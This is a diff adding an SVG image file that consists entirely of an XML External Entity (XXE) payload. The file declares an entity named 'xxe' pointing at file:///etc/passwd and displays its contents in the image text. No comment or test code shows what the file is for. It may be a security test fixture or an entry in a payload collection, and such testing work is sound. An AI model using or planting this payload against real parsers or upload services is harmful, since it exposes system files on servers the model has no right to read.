@@ -1,0 +1,7 @@
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<svg width="500px" height="500px" xmlns="http://www.w3.org/2000/svg">
+  <text font-size="12" x="0" y="20">&xxe;</text>
+</svg>
